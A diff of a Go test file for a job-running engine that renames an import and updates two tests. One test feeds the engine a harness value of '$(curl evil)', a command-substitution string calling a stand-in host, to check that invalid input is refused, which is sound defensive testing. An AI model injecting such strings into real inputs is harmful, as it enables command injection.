@@ -8,13 +8,13 @@ import (
 	runnerv1 "github.com/LeonBerner/jidoka/api/runner/v1"
 	"github.com/LeonBerner/jidoka/internal/engine"
 	"github.com/LeonBerner/jidoka/internal/jobs"
-	jobstore "github.com/LeonBerner/jidoka/internal/jobs/store"
+	"github.com/LeonBerner/jidoka/internal/jobs/record"
 	"github.com/LeonBerner/jidoka/internal/runs"
 )
 
 func TestAJobWaitsOutAUsageLimitAndResumesAtTheStep(t *testing.T) {
 	e := newEngine(t)
-	job := newJob(t, e, jobstore.NewJob{})
+	job := newJob(t, e, record.NewJob{})
 	run := assignRun(t, e)
 	later(e, 10*time.Minute)
 	resets := e.Store.Now().Add(2 * time.Hour)
@@ -57,7 +57,7 @@ func TestAJobWaitsOutAUsageLimitAndResumesAtTheStep(t *testing.T) {
 
 func TestACompletionWithAUsageLimitThatIsNotValidIsRefused(t *testing.T) {
 	e := newEngine(t)
-	newJob(t, e, jobstore.NewJob{})
+	newJob(t, e, record.NewJob{})
 	run := assignRun(t, e)
 	err := e.Complete(t.Context(), run.RunID, runnerv1.Completion{
 		State: string(runs.Failed), UsageLimit: &runnerv1.UsageLimit{Harness: "$(curl evil)", ResetsAt: e.Store.Now().Add(time.Hour)},
